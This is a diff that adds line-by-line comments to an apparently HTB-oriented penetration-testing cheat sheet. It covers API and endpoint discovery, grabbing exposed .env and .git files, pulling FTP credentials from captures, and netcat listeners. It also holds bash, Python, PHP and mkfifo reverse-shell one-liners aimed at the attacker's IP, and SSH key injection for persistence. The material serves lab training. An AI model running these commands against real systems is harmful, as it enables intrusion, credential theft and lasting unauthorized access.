@@ -462,28 +462,50 @@ APIs often expose auto-generated definitions, documentation, or dedicated routin
 ```bash
 # 1. Quick check for exposed OpenAPI / Swagger specs
 #> If the API schema is exposed, you get the full endpoint map with no fuzzing at all
+#- curl -s : silent mode (no progress bar)
+#- -k : does not verify the TLS certificate (useful with self-signed certs)
+#- jq -r '.paths | keys[]' : extracts, as raw text, the list of paths defined in the schema
+#- 2>/dev/null : discards errors if the response is not valid JSON
 curl -sk https://$DOMAIN/openapi.json | jq -r '.paths | keys[]' 2>/dev/null
 curl -sk https://$DOMAIN/swagger.json | jq -r '.paths | keys[]' 2>/dev/null
 
 # 2. Fuzz API documentation with SecLists
 #> If the schema isn't at the standard URL, look for where the documentation is exposed
+#- -u .../FUZZ : the word FUZZ is replaced by each wordlist entry
+#- -w <file> : wordlist of API documentation paths
+#- -mc 200,301,302 : shows only responses with these status codes (match codes)
 ffuf -u https://$DOMAIN/FUZZ -w /usr/share/seclists/Discovery/Web-Content/swagger.txt -mc 200,301,302
 
 # 3. KITERUNNER, quick API scan (routes-small.kite)
 #> Kiterunner knows thousands of real API routes (not just words): finds endpoints a generic wordlist would miss
 # NOTE: routes in the .kite file already include the /api/ prefix; point at the vhost root
+#- kr scan <url> : scans the host using the compiled route dataset
+#- -w ...routes-small.kite : compact API route dataset
+#- --fail-status-codes 404 : treats 404s as "not found" (drops them from output)
+#- -x 5 : 5 parallel requests per target (concurrency)
 kr scan https://$DOMAIN -w ~/Tools/kiterunner/routes-small.kite --fail-status-codes 404 -x 5
 
 # 4. KITERUNNER, forced deep scan (routes-large.kite)
 #> If the small wordlist finds nothing, move to the extended dataset before giving up on the API
+#- -w ...routes-large.kite : extended API route dataset
+#- --kitebuilder-full-scan : tries every method/route combination in the dataset (slower but thorough)
+#- --fail-status-codes 404 : drops 404s
+#- -x 5 : 5 parallel requests
 kr scan https://$DOMAIN -w ~/Tools/kiterunner/routes-large.kite --kitebuilder-full-scan --fail-status-codes 404 -x 5
 
 # 5. KITERUNNER, bruteforce with a text wordlist (SecLists)
 #> Variant with a classic text wordlist, when you prefer words over precompiled routes
+#- kr brute <url> : bruteforces endpoints using a text wordlist
+#- -w <file> : wordlist of API endpoints
+#- -x 5 : 5 parallel requests
 kr brute https://$DOMAIN/api -w /usr/share/seclists/Discovery/Web-Content/api/api-endpoints.txt -x 5
 
 # 6. Automatic endpoint & JS route crawling with Katana
 #> Follows links and parses client-side JS (-jc) to find endpoints a simple crawler would miss
+#- -u <url> : crawl starting URL
+#- -jc : enables JavaScript parsing (JS crawling) to extract hidden endpoints
+#- -d 3 : maximum crawl depth (3 link levels)
+#- -o scans/katana_endpoints.txt : saves the found endpoints to a file
 katana -u https://$DOMAIN -jc -d 3 -o scans/katana_endpoints.txt
 ```
 
@@ -491,6 +513,8 @@ katana -u https://$DOMAIN -jc -d 3 -o scans/katana_endpoints.txt
 ```bash
 # 1. Immediate check for sensitive files & configs
 #> robots.txt often reveals paths the admin wanted hidden; .env/.git expose secrets and source code
+#- curl -s : silent mode
+#- -k : skips TLS certificate verification
 curl -sk https://$DOMAIN/robots.txt               # Paths excluded from crawlers
 curl -sk https://$DOMAIN/sitemap.xml              # Site map
 curl -sk https://$DOMAIN/.env                     # Environment variables / secrets / API keys
@@ -499,11 +523,17 @@ curl -sk https://$DOMAIN/config.php.bak           # Backup config file
 
 # 2. Dump an exposed .git repository (if .git/HEAD responds 200)
 #> An exposed .git lets you rebuild the whole repository, including credentials removed in past commits
+#- git-dumper <url/.git/> <dir> : downloads and rebuilds the exposed Git repository into the given folder
+#- git log -p : shows the full commit history with diffs (patches) to hunt for removed secrets
 git-dumper https://$DOMAIN/.git/ files/git_dump/
 cd files/git_dump && git log -p
 
 # 3. Analysis of downloaded PCAP files (search for cleartext HTTP / FTP / Telnet credentials)
 #> Unencrypted protocols send credentials in cleartext over the wire: extract them straight from the pcap
+#- tshark -r <file> : reads a saved capture file instead of capturing live
+#- -Y "<filter>" : Wireshark display filter on the FTP USER/PASS commands
+#- -T fields : prints only the selected fields instead of the detailed view
+#- -e <field> : field to extract (here the FTP command and its argument)
 tshark -r files/capture.pcap -Y "ftp.request.command == USER || ftp.request.command == PASS" -T fields -e ftp.request.command -e ftp.request.arg
 ```
 
@@ -511,13 +541,19 @@ tshark -r files/capture.pcap -Y "ftp.request.command == USER || ftp.request.comm
 ```bash
 # 1. Command-line search with searchsploit
 #> Once you've identified the exact software version, immediately check for a ready public exploit
+#- searchsploit "<term>" : searches the local Exploit-DB database for matching exploits
 searchsploit "SoftwareName 1.2.3"
 # Copy the exploit into the exploits/ folder
 #> Copy the found PoC into your working folder instead of editing it inside searchsploit's shared repository
+#- -m <id|file> : mirrors (copies) the given exploit into the current folder
 searchsploit -m 12345.py exploits/
 
 # 2. Set up an isolated Python virtual environment for modern PoCs
 #> Modern PoCs require specific dependencies: isolate them in a venv so you don't break your system Python
+#- python3 -m venv venv : creates a Python virtual environment in the venv folder
+#- source venv/bin/activate : activates the environment (isolates pip and packages)
+#- pip install -r requirements.txt : installs the PoC's dependencies (falls back to requests)
+#- --target/--lhost/--lport : typical PoC arguments (target, your IP, listener port)
 cd exploits/
 python3 -m venv venv && source venv/bin/activate
 pip install -r requirements.txt 2>/dev/null || pip install requests
@@ -541,10 +577,16 @@ Once you've found a command injection point or RCE, open a stable interactive sh
 ```bash
 # Standard listener with history and arrow-key support
 #> rlwrap adds command history and arrow keys to the received shell: much more comfortable than plain nc
+#- rlwrap : wraps nc adding readline (history and arrow keys)
+#- nc -l : puts netcat in listen mode
+#- -v : verbose output (shows the incoming connection)
+#- -n : no DNS resolution (IPs only)
+#- -p $LPORT : port to listen on
 rlwrap nc -lvnp $LPORT
 
 # Alternative: advanced, self-stabilizing Penelope listener
 #> Penelope automatically stabilizes the shell (no manual stty): handy when you want to skip steps
+#- penelope $LPORT : starts the listener on the given port and auto-stabilizes the received shell
 penelope $LPORT
 ```
 
@@ -562,18 +604,32 @@ penelope $LPORT
 ```bash
 # 1. Classic Bash TCP
 #> The simplest payload: works anywhere bash is present, but gets blocked if a WAF filters `/dev/tcp`
+#- bash -c '<...>' : runs the string as a bash command
+#- bash -i : interactive shell
+#- >& /dev/tcp/IP/PORT : redirects stdout+stderr to the TCP connection (bash's virtual device)
+#- 0>&1 : ties stdin to the same connection too (bidirectional shell)
 bash -c 'bash -i >& /dev/tcp/'$TUN0'/'$LPORT' 0>&1'
 
 # 2. Python3 Reverse Shell
 #> Alternative when bash is unavailable or restricted: almost every Linux system has Python3 installed
+#- python3 -c '<...>' : runs the Python code passed as a string
+#- s.connect((IP,PORT)) : opens the socket to your listener
+#- os.dup2(s.fileno(),0/1/2) : redirects stdin/stdout/stderr onto the socket
+#- pty.spawn("/bin/bash") : launches bash inside a pseudo-terminal (more stable shell)
 python3 -c 'import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect(("'$TUN0'",'$LPORT'));os.dup2(s.fileno(),0); os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);import pty;pty.spawn("/bin/bash")'
 
 # 3. PHP Reverse Shell (One-liner from a webshell)
 #> To paste into a webshell or an injectable parameter of a PHP app: no file to upload
+#- php -r '<...>' : runs the PHP code passed as a string
+#- fsockopen(IP,PORT) : opens the connection to the listener
+#- exec("/bin/sh -i <&3 >&3 2>&3") : launches a shell with its descriptors tied to the socket (fd 3)
 php -r '$sock=fsockopen("'$TUN0'",'$LPORT');exec("/bin/sh -i <&3 >&3 2>&3");'
 
 # 4. Mkfifo / Netcat without the -e flag
 #> If your nc doesn't support -e (the "minimal" build shipped by many distros by default), this FIFO trick still works
+#- mkfifo /tmp/f : creates a named pipe used for the I/O loop
+#- cat /tmp/f | /bin/sh -i : feeds whatever arrives on the pipe into the shell
+#- | nc IP PORT >/tmp/f : the shell's output goes to nc and replies flow back into the pipe (loop)
 rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc $TUN0 $LPORT >/tmp/f
 ```
 > 🔗 Universal payload generator: [RevShells.com][(https://www.revshells.com/)
@@ -584,6 +640,8 @@ Run exactly this sequence to get a fully working shell with `Ctrl+C`, `clear`, T
 ```bash
 # Step 1: On the target, spawn a Python pseudo-terminal
 #> Turns the "dumb" shell you got into a real pseudo-terminal: first step toward working Ctrl+C and autocomplete
+#- python3 -c '<...>' : runs the inline Python code
+#- pty.spawn("/bin/bash") : starts bash inside a real pseudo-terminal (no longer a "dumb" shell)
 python3 -c 'import pty; pty.spawn("/bin/bash")'
 
 # Step 2: Background the shell
@@ -591,15 +649,20 @@ python3 -c 'import pty; pty.spawn("/bin/bash")'
 
 # Step 3: On your local Kali terminal, disable character echo and bring the shell back to foreground
 #> Hands control of special keys to the remote terminal instead of your local one: so Ctrl+C won't kill your session
+#- stty raw : disables local key processing (passes everything raw to the remote shell)
+#- -echo : does not locally reprint the typed characters
+#- fg : brings back to foreground the shell backgrounded with Ctrl+Z
 stty raw -echo; fg
 # Press ENTER twice
 
 # Step 4: On the target, set the right environment variables and size
 #> Without TERM set, clear/vim/less behave badly or crash in the remote shell
+#- export TERM=xterm-256color : declares the terminal type (enables colors and screen control)
 export TERM=xterm-256color
 
 # Match the values of your own terminal (check with 'stty size' on Kali):
 #> Aligns the remote terminal size with yours: avoids text wrapping at the wrong point
+#- stty rows 38 cols 160 : sets the remote shell's rows and columns (use the values from 'stty size')
 stty rows 38 cols 160
 ```
 
@@ -609,18 +672,26 @@ If the user has a home folder and port 22 is open, inject your public key to get
 ```bash
 # Manual public key injection on the target (key ~/.ssh/htb.pub)
 #> An unstable shell becomes a solid, persistent SSH session: paste your public key here
+#- mkdir -p ~/.ssh : creates the .ssh folder if missing (-p doesn't error if it already exists)
+#- echo "<key>" >> authorized_keys : appends your public key to the authorized logins
+#- chmod 700 ~/.ssh / chmod 600 authorized_keys : permissions sshd requires (otherwise it rejects the key)
 mkdir -p ~/.ssh && echo "ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAA<YOUR_PUBLIC_KEY_HERE> kali@attacker" >> ~/.ssh/authorized_keys && chmod 700 ~/.ssh && chmod 600 ~/.ssh/authorized_keys
 
 # Automatic public key injection via an HTTP server on Kali (curl over tun0)
 #> Faster than manual copy-paste: the target downloads your key directly from your HTTP server
+#- curl -s http://$TUN0:8000/htb.pub : silently downloads your public key from the HTTP server on Kali
+#- >> authorized_keys : appends it to the authorized logins file
 mkdir -p ~/.ssh && curl -s http://$TUN0:8000/htb.pub >> ~/.ssh/authorized_keys && chmod 700 ~/.ssh && chmod 600 ~/.ssh/authorized_keys
 
 # Copy the SSH key to the target with ssh-copy-id (if you know the user's password)
 #> If you already have the password, ssh-copy-id automates key injection with no manual file editing
+#- ssh-copy-id : installs the public key into the remote user's authorized_keys
+#- -i ~/.ssh/htb.pub : public key to install
 ssh-copy-id -i ~/.ssh/htb.pub $USER@$IP
 
 # SSH connection with a dedicated private key
 #> From here on you log in without a password: stable shell, no timeouts, no reverse shell to recreate
+#- ssh -i ~/.ssh/htb : uses this private key to authenticate (identity file)
 ssh -i ~/.ssh/htb $USER@$IP
 ```
 
